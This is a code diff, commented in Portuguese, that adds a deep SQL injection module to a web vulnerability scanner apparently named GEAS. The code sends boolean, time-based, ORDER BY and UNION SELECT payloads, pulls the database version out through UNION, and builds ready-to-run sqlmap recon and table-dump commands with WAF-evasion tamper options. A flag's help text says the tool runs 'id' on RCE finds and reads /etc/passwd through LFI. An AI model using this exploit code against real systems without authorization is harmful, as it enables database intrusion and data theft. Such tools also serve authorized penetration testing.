@@ -543,6 +543,24 @@ IDOR_NAMES = {"id", "uid", "userid", "user_id", "user", "account", "acct", "prof
               "ticket", "report", "report_id", "customer", "cart"}
 
 
+SQL_ERR = [
+    ("mysql", re.compile(r"You have an error in your SQL syntax|SQL syntax.*?MySQL|mysqli?_|MySqlException|MariaDB", re.I)),
+    ("mssql", re.compile(r"Unclosed quotation mark|Microsoft OLE DB|SQLServer|System\.Data\.SqlClient|Incorrect syntax near", re.I)),
+    ("oracle", re.compile(r"ORA-[0-9]{5}", re.I)),
+    ("postgresql", re.compile(r"PostgreSQL.*ERROR|pg_query\(|syntax error at or near|unterminated quoted string", re.I)),
+    ("sqlite", re.compile(r"SQLite|sqlite3\.|unrecognized token|near \"[^\"]*\": syntax error|no such column|ORDER BY term out of range", re.I)),
+]
+SQL_ANY_ERR = re.compile("|".join("(?:%s)" % p.pattern for _, p in SQL_ERR), re.I)
+POINT_TYPES = {"sqli", "xss", "html-injection", "lfi", "rce", "ssti", "ssrf", "redirect", "idor", "hidden-param"}
+
+
+def _dbms_from_error(text):
+    for name, rx in SQL_ERR:
+        if rx.search(text):
+            return name
+    return None
+
+
 def scan_text_for_dom_and_secrets(where, text):
     """Retorna (dom_findings, secret_findings) para um trecho de codigo/HTML."""
     dom, secrets = [], []
@@ -599,6 +617,7 @@ class Scanner:
         self.dirs = []
         self.js_urls = set()     # arquivos .js externos p/ analise DOM/segredos
         self._dom_seen = set()
+        self.sqli_results = []
 
     def vlog(self, *a):
         if self.verbose:
@@ -965,7 +984,7 @@ class Scanner:
                     r = self.http.request(ep + sep + urllib.parse.urlencode({name: val}))
                     if r is None or r.error:
                         continue
-                    reflected = is_can and marker in r.text
+                    reflected = is_can and marker in r.text and not SQL_ANY_ERR.search(r.text)
                     changed = (r.status != bstat) or (abs(r.length - blen) > 24)
                     if reflected or changed:
                         return (name, val, reflected, r.status, r.length)
@@ -1078,7 +1097,216 @@ class Scanner:
         if f.get("evidence"):
             print("        " + dim("evidencia: " + _short(str(f["evidence"]), 120)))
 
+    # ---- SQLi profundo: tecnica, DBMS, colunas UNION, versao e comando sqlmap ----
+    def run_sqli_deep(self, force=False):
+        targets, seen = [], set()
+        for ip in self.inj_points:
+            key = (ip["base"], ip["param"], ip["method"])
+            if key in seen:
+                continue
+            flagged = any(f["type"] == "sqli" and f.get("param") == ip["param"]
+                          and f["matched_at"].split("?")[0] == ip["base"] for f in self.findings)
+            if force or flagged:
+                seen.add(key)
+                targets.append(ip)
+        if not targets:
+            return
+        print(bold(blue("[*] SQLi profundo em %d ponto(s): tecnica, DBMS, UNION, versao e comando sqlmap" % len(targets))))
+        for ip in targets:
+            try:
+                res = self._sqli_analyze(ip)
+            except Exception as e:
+                res = {"base": ip["base"], "param": ip["param"], "method": ip["method"], "error": str(e)}
+            self.sqli_results.append(res)
+            self._print_sqli(res)
+
+    def _sqli_text(self, resp, payload, orig):
+        # troca o payload refletido pelo valor original: reflexao nao conta como resultado do SQL
+        if not resp or resp.error:
+            return ""
+        t = resp.text.replace(html.escape(payload, quote=True), html.escape(orig, quote=True))
+        return t.replace(payload, orig)
+
+    def _bool_probe(self, ip, val, numeric):
+        pairs = ([(" AND 1=1-- -", " AND 1=2-- -"), (" AND 1=1", " AND 1=2")] if numeric
+                 else [("' AND '1'='1'-- -", "' AND '1'='2'-- -"), ("' AND '1'='1", "' AND '1'='2"),
+                       ("') AND ('1'='1", "') AND ('1'='2")])
+        b = self._send_inj(ip, val)
+        if b is None or b.error:
+            return None
+        for ts, fs in pairs:
+            tp, fp = val + ts, val + fs
+            rt, rf = self._send_inj(ip, tp), self._send_inj(ip, fp)
+            if not rt or not rf or rt.error or rf.error:
+                continue
+            tt = self._sqli_text(rt, tp, val)
+            ft = self._sqli_text(rf, fp, val)
+            if tt and tt == b.text and ft != b.text:
+                return (ts, fs, len(tt), len(ft))
+        return None
+
+    def _sqli_analyze(self, ip):
+        orig0 = str(ip["params"].get(ip["param"], "1")) or "1"
+        numeric = orig0.lstrip("-").isdigit()
+        # o valor da URL pode nao retornar linhas (ex: 'test'): escolhe um que gere base booleana
+        cands = [orig0] + (["1", "2", "3"] if numeric else ["admin", "alice", "bob"])
+        chosen, hit = orig0, None
+        for cv in cands:
+            hit = self._bool_probe(ip, cv, numeric)
+            if hit:
+                chosen = cv
+                break
+        orig = chosen
+        res = {"base": ip["base"], "method": ip["method"], "param": ip["param"], "orig": orig,
+               "context": "numeric" if numeric else "string", "dbms": None, "techniques": [],
+               "columns": None, "union_col": None, "extracted": None, "waf": False,
+               "sqlmap": None, "sqlmap_dump": None, "notes": []}
+        pre = orig if numeric else orig + "'"
+
+        def req(payload):
+            r = self._send_inj(ip, payload)
+            return r, self._sqli_text(r, payload, orig)
+
+        base, base_t = req(orig)
+        if base is None or base.error:
+            res["notes"].append("sem resposta na base")
+            return res
+
+        # 1) error-based
+        er, et = req(orig + "'")
+        if er and not er.error:
+            if SQL_ANY_ERR.search(et) and not SQL_ANY_ERR.search(base_t):
+                res["techniques"].append("E")
+                res["dbms"] = _dbms_from_error(et)
+            if er.status in (403, 406, 501) and base.status == 200:
+                res["waf"] = True
+
+        # 2) boolean-based (ja validado na escolha do valor)
+        if hit:
+            res["techniques"].append("B")
+            res["notes"].append("booleano: TRUE igual a base, FALSE difere (%d x %d chars)" % (hit[2], hit[3]))
+            if chosen != orig0:
+                res["notes"].append("valor '%s' da URL nao retornava linhas; usei '%s' como base" % (orig0, chosen))
+
+        # 3) time-based (so se as outras tecnicas nao confirmaram)
+        if not res["techniques"]:
+            sleeps = ([" AND SLEEP(3)-- -", " AND pg_sleep(3)-- -"] if numeric
+                      else ["' AND SLEEP(3)-- -", "' AND pg_sleep(3)-- -"])
+            for s in sleeps:
+                r = self._send_inj(ip, orig + s)
+                if r and not r.error and r.elapsed >= base.elapsed + 2.5:
+                    res["techniques"].append("T")
+                    res["notes"].append("tempo: %.1fs vs base %.1fs" % (r.elapsed, base.elapsed))
+                    break
+
+        # 4) numero de colunas (ORDER BY)
+        cols = None
+        for n in range(1, 13):
+            r, t = req(pre + " ORDER BY %d-- -" % n)
+            if r is None or r.error:
+                break
+            if SQL_ANY_ERR.search(t) or r.status == 500:
+                cols = n - 1 if n > 1 else None
+                break
+        res["columns"] = cols
+
+        # 5) UNION: descobre a coluna que aparece na resposta
+        if cols:
+            for i in range(1, cols + 1):
+                vals = ["NULL"] * cols
+                mk = "geasU%d" % i
+                vals[i - 1] = "'%s'" % mk
+                _, t = req(pre + " UNION SELECT " + ",".join(vals) + "-- -")
+                if mk in t:
+                    res["union_col"] = i
+                    res["techniques"].append("U")
+                    break
+
+        # 6) versao do banco via UNION (so se achou a coluna)
+        if res["union_col"]:
+            cands_expr = {"mysql": "CONCAT('geasS',@@version,'geasE')",
+                          "mssql": "'geasS'+@@version+'geasE'",
+                          "postgresql": "'geasS'||version()||'geasE'",
+                          "sqlite": "'geasS'||sqlite_version()||'geasE'"}
+            order = ([res["dbms"]] if res["dbms"] in cands_expr else []) + \
+                    [k for k in cands_expr if k != res["dbms"]]
+            for db in order:
+                vals = ["NULL"] * cols
+                vals[res["union_col"] - 1] = cands_expr[db]
+                _, t = req(pre + " UNION SELECT " + ",".join(vals) + "-- -")
+                m = re.search(r"geasS(.*?)geasE", t)
+                if m:
+                    res["extracted"] = {"dbms": db, "version": m.group(1)}
+                    res["dbms"] = res["dbms"] or db
+                    break
+
+        res["sqlmap"], res["sqlmap_dump"] = self._sqlmap_cmds(ip, res)
+        return res
+
+    def _sqlmap_cmds(self, ip, res):
+        params = dict(ip["params"])
+        params[ip["param"]] = res["orig"]
+        parts = ["sqlmap"]
+        if ip["method"] == "GET":
+            parts += ["-u", '"%s?%s"' % (ip["base"], urllib.parse.urlencode(params))]
+        else:
+            parts += ["-u", '"%s"' % ip["base"], '--data="%s"' % urllib.parse.urlencode(params)]
+        parts += ["-p", ip["param"]]
+        if res["dbms"]:
+            parts.append("--dbms=%s" % res["dbms"])
+        tech = "".join(t for t in "BEUTSQ" if t in res["techniques"]) or "BEUSTQ"
+        parts.append("--technique=%s" % tech)
+        parts += ["--level=3", "--risk=2", "--batch", "--random-agent"]
+        cookie = self.http.extra_headers.get("Cookie")
+        if cookie:
+            parts.append('--cookie="%s"' % cookie)
+        if res["waf"]:
+            parts.append("--tamper=between,randomcase,space2comment")
+        base = " ".join(parts)
+        if res["dbms"] == "sqlite":
+            recon = base + " --banner --tables"
+        else:
+            recon = base + " --banner --current-user --current-db --dbs"
+        dump = base + " --tables"
+        return recon, dump
+
+    def _print_sqli(self, r):
+        if r.get("error"):
+            print("  " + red("[!] SQLi %s: %s" % (r.get("param"), r["error"])))
+            return
+        tech = "".join(t for t in "BEUT" if t in r["techniques"])
+        col = green if tech else dim
+        print("  %s param %s (%s)  tecnicas: %s  dbms: %s  colunas: %s" % (
+            col("[SQLi]"), cyan(r["param"]), r["method"], bold(tech or "-"),
+            r["dbms"] or "?", r["columns"] or "?"))
+
+    def _sqli_section(self):
+        if not self.sqli_results:
+            return
+        label = {"E": "erro", "B": "booleano", "U": "UNION", "T": "tempo"}
+        self._section("SQLi  (analise profunda + comando sqlmap)")
+        for r in self.sqli_results:
+            if r.get("error"):
+                print("  " + red("erro: %s" % r["error"]))
+                continue
+            techs = [label[t] for t in "EBUT" if t in r["techniques"]]
+            print("\n  " + bold(r["param"]) + dim("  (%s, contexto %s)" % (r["method"], r["context"])))
+            print("     url      " + r["base"])
+            print("     tecnicas " + (", ".join(techs) if techs else dim("nenhuma confirmada pelo geas (sqlmap decide)")))
+            print("     dbms     %s   colunas %s   waf %s" % (r["dbms"] or "?", r["columns"] or "?",
+                                                            "sim" if r["waf"] else "nao"))
+            if r["extracted"]:
+                print("     versao   " + green(bold(r["extracted"]["version"])) +
+                      dim("  (via UNION, %s)" % r["extracted"]["dbms"]))
+            for n in r["notes"]:
+                print("     nota     " + dim(n))
+            print("     " + bold("sqlmap (recon):"))
+            print("       " + cyan(r["sqlmap"]))
+            print("     " + bold("sqlmap (dump):") + " " + cyan(r["sqlmap_dump"]) +
+                  dim("   # depois: -D <banco> -T <tabela> --dump"))
+
     # ---- fase --test: confirmar/explorar os achados ----
+
     def verify(self):
         if not self.findings:
             return
@@ -1143,6 +1371,13 @@ class Scanner:
         return "NAO CONFIRMADO", "nao refletiu cru nesse reenvio"
 
     def _v_sqli(self, f):
+        for r in self.sqli_results:
+            if (r.get("base") == f["matched_at"].split("?")[0] and r.get("param") == f.get("param")
+                    and r.get("techniques")):
+                tech = "".join(t for t in "BEUT" if t in r["techniques"])
+                ext = (" | versao: %s" % r["extracted"]["version"]) if r.get("extracted") else ""
+                return "CONFIRMADO", "tecnicas %s, dbms %s, %s coluna(s)%s" % (
+                    tech, r.get("dbms") or "?", r.get("columns") or "?", ext)
         if "time" in f.get("template", ""):
             ip = self._ip_for(f)
             pay = f.get("payload", "1' AND SLEEP(5)-- -")
@@ -1316,13 +1551,21 @@ class Scanner:
         pad = max(0, W - 3 - _vislen(mid))
         print("\n" + left + mid + mag(BAR * pad))
 
-    def report(self, json_path=None):
+    def report(self, json_path=None, html_path=None):
         W = 72
         order = ["critical", "high", "medium", "low", "info"]
-        byev = defaultdict(list)
+        seen_pt, kept = set(), []
         for f in self.findings:
+            if f["type"] in POINT_TYPES:
+                k = (f["type"], f["matched_at"].split("?")[0], f.get("param"))
+                if k in seen_pt:
+                    continue
+                seen_pt.add(k)
+            kept.append(f)
+        byev = defaultdict(list)
+        for f in kept:
             byev[f["severity"]].append(f)
-        total = len(self.findings)
+        total = len(kept)
         confirmed = sum(1 for f in self.findings
                         if (f.get("verification") or {}).get("status") == "CONFIRMADO")
 
@@ -1395,18 +1638,23 @@ class Scanner:
                     for ref in (f.get("reference") or [])[:2]:
                         print("     " + dim("ref  ") + ref)
 
+        self._sqli_section()
         self._footer(byev, order)
 
         if json_path:
             data = {"target": self.target, "generated": time.strftime("%Y-%m-%d %H:%M:%S"),
                     "technologies": sorted(self.tech),
                     "comments": [{"url": u, "comment": c} for u, c in self.comments],
-                    "findings": self.findings, "directories": self.dirs,
+                    "findings": self.findings, "directories": self.dirs, "sqli": self.sqli_results,
                     "injection_points": [{"url": i["base"], "param": i["param"],
                                           "method": i["method"]} for i in self.inj_points]}
             with open(json_path, "w", encoding="utf-8") as fh:
                 json.dump(data, fh, indent=2, ensure_ascii=False)
             print(green("\n[+] JSON salvo em: %s" % json_path))
+
+        if html_path:
+            write_html(html_path, self)
+            print(green("[+] Relatorio HTML salvo em: %s" % html_path))
 
     def _footer(self, byev, order):
         W = 72
@@ -1436,6 +1684,83 @@ _ANSI_RE = re.compile(r"\x1b\[[0-9;]*m")
 
 def _vislen(s):
     return len(_ANSI_RE.sub("", s))
+
+
+CSS_REPORT = """
+body{font-family:system-ui,sans-serif;background:#0f172a;color:#e2e8f0;margin:0;padding:28px}
+h1{margin:0 0 4px;font-size:22px;color:#67e8f9;letter-spacing:2px}
+h2{color:#a5b4fc;border-bottom:1px solid #334155;padding-bottom:6px;margin-top:32px}
+.sub{color:#94a3b8;font-size:13px;margin-bottom:18px}
+.chip{display:inline-block;color:#fff;padding:3px 10px;border-radius:999px;margin-right:6px;font-size:12px;font-weight:600}
+.card{background:#1e293b;border:1px solid #334155;border-radius:10px;padding:14px 16px;margin:12px 0}
+.head{margin-bottom:8px}
+.sev{color:#fff;padding:2px 8px;border-radius:6px;font-size:11px;font-weight:700;margin-right:6px}
+.st{font-size:11px;padding:2px 8px;border-radius:6px;margin-left:6px;background:#334155}
+.st-confirmado{background:#15803d}.st-provavel{background:#a16207}.st-manual{background:#0e7490}
+table{width:100%;border-collapse:collapse;font-size:13px}
+th{text-align:left;width:90px;color:#94a3b8;vertical-align:top;padding:3px 6px 3px 0}
+td{padding:3px 0;word-break:break-all}
+pre{background:#0b1220;padding:10px;border-radius:6px;white-space:pre-wrap;word-break:break-all;color:#a7f3d0;font-size:12.5px}
+button{background:#334155;color:#e2e8f0;border:0;border-radius:6px;padding:4px 10px;cursor:pointer;margin-top:6px}
+"""
+
+
+def write_html(path, sc):
+    e = html.escape
+    order = ["critical", "high", "medium", "low", "info"]
+    colors = {"critical": "#b91c1c", "high": "#ea580c", "medium": "#ca8a04", "low": "#0e7490", "info": "#4338ca"}
+    chips = " ".join('<span class="chip" style="background:%s">%s %d</span>' % (
+        colors[s], s.upper(), sum(1 for f in sc.findings if f["severity"] == s))
+        for s in order if any(f["severity"] == s for f in sc.findings))
+    body = ['<h1>GEAS</h1>',
+            '<div class="sub">%s &middot; %s &middot; %d achado(s)</div>' % (
+                e(sc.target), time.strftime("%Y-%m-%d %H:%M"), len(sc.findings)),
+            chips]
+    if sc.sqli_results:
+        body.append("<h2>SQLi &mdash; analise profunda + sqlmap</h2>")
+        n = 0
+        for r in sc.sqli_results:
+            if r.get("error"):
+                body.append('<div class="card">erro: %s</div>' % e(r["error"]))
+                continue
+            techs = ", ".join(t for t in ["erro", "booleano", "UNION", "tempo"]
+                              if {"erro": "E", "booleano": "B", "UNION": "U", "tempo": "T"}[t]
+                              in r["techniques"]) or "nenhuma confirmada pelo geas"
+            rows = "<tr><th>url</th><td><code>%s</code></td></tr>" % e(r["base"])
+            rows += "<tr><th>param</th><td>%s (%s, contexto %s)</td></tr>" % (
+                e(r["param"]), e(r["method"]), e(r["context"]))
+            rows += "<tr><th>tecnicas</th><td>%s</td></tr>" % e(techs)
+            rows += "<tr><th>dbms / colunas</th><td>%s / %s &nbsp; waf: %s</td></tr>" % (
+                e(str(r["dbms"] or "?")), e(str(r["columns"] or "?")), "sim" if r["waf"] else "nao")
+            if r["extracted"]:
+                rows += "<tr><th>versao</th><td><b>%s</b> (via UNION)</td></tr>" % e(r["extracted"]["version"])
+            for note in r["notes"]:
+                rows += "<tr><th>nota</th><td>%s</td></tr>" % e(note)
+            body.append('<div class="card"><table>%s</table>' % rows)
+            for label, cmd in (("sqlmap (recon)", r["sqlmap"]), ("sqlmap (dump)", r["sqlmap_dump"])):
+                n += 1
+                body.append('<b>%s</b><pre id="c%d">%s</pre><button onclick="cp(\'c%d\')">copiar</button>' % (
+                    label, n, e(cmd), n))
+            body.append("</div>")
+    body.append("<h2>Achados (%d)</h2>" % len(sc.findings))
+    for f in sorted(sc.findings, key=lambda x: order.index(x["severity"])):
+        v = f.get("verification") or {}
+        st = v.get("status")
+        stag = ('<span class="st st-%s">%s</span>' % (e(st.lower().replace(" ", "-")), e(st))) if st else ""
+        rows = ""
+        for k, val in (("url", f["matched_at"]), ("param", f.get("param")), ("payload", f.get("payload")),
+                       ("evidencia", f.get("evidence")), ("teste", v.get("detail"))):
+            if val:
+                rows += "<tr><th>%s</th><td><code>%s</code></td></tr>" % (k, e(str(val)))
+        body.append('<div class="card"><div class="head"><span class="sev" style="background:%s">%s</span>'
+                    '<b>%s</b>%s</div><table>%s</table></div>' % (
+                        colors[f["severity"]], e(f["severity"].upper()), e(f["name"]), stag, rows))
+    doc = ("<!DOCTYPE html><html lang=\"pt-br\"><head><meta charset=\"utf-8\">"
+           "<title>geas - %s</title><style>%s</style></head><body>%s"
+           "<script>function cp(id){navigator.clipboard.writeText(document.getElementById(id).innerText)}</script>"
+           "</body></html>") % (e(sc.target), CSS_REPORT, "".join(body))
+    with open(path, "w", encoding="utf-8") as fh:
+        fh.write(doc)
 
 
 def _short(s, n):
@@ -1497,6 +1822,9 @@ def main():
     ap.add_argument("--no-params", action="store_true", help="nao minera parametros escondidos")
     ap.add_argument("--no-templates", action="store_true")
     ap.add_argument("--no-crawl", action="store_true")
+    ap.add_argument("--sqli", action="store_true",
+                    help="analisa SQLi em TODOS os pontos de injecao (nao so os flagados)")
+    ap.add_argument("--html", metavar="ARQ", help="gera relatorio HTML (com comandos sqlmap)")
     ap.add_argument("--test", action="store_true",
                     help="apos achar, CONFIRMA/explora cada vuln (roda id no RCE, le /etc/passwd no LFI, diff booleano no SQLi, troca id no IDOR, etc.)")
     ap.add_argument("--xss-only", action="store_true", help="so spider + modulo XSS")
@@ -1582,6 +1910,7 @@ def main():
         if sc.do_templates:
             sc.run_http_templates()
             sc.run_fuzz_templates()
+        sc.run_sqli_deep(force=args.sqli)
         sc.run_xss()
         sc.run_js_dom_scan()
         if sc.do_templates:
@@ -1589,10 +1918,10 @@ def main():
         sc.dirbrute()
         if args.test:
             sc.verify()
-        sc.report(json_path=args.output)
+        sc.report(json_path=args.output, html_path=args.html)
     except KeyboardInterrupt:
         print(yellow("\n[!] Interrompido. Relatorio parcial..."))
-        sc.report(json_path=args.output)
+        sc.report(json_path=args.output, html_path=args.html)
         sys.exit(130)
 
 
